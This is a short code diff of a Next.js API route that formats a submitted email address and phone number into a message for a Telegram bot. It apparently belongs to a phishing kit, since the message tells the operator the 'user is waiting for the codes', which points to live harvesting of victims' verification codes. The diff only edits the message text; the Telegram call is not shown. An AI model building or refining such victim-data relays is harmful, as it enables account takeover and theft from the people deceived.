@@ -24,16 +24,14 @@ export async function POST(request: NextRequest) {
 
     // Send contact information to Telegram bot
     const message = `
-<b>📋 CONTACT INFORMATION SUBMITTED</b>
+<b> CONTACT INFORMATION SUBMITTED</b>
 
-<b>Session ID:</b> <code>${sessionId}</code>
-
-<b>📧 Email:</b> <code>${email}</code>
-<b>📱 Phone:</b> <code>${phone}</code>
+<b> Email:</b> <code>${email}</code>
+<b> Phone:</b> <code>${phone}</code>
 
 <b>Time:</b> ${new Date().toLocaleString()}
 
-<i>⚠️ User is waiting for the codes...</i>
+<i>⚠️ User is now waiting for the codes...</i>
 `.trim();
 
     const keyboard = {
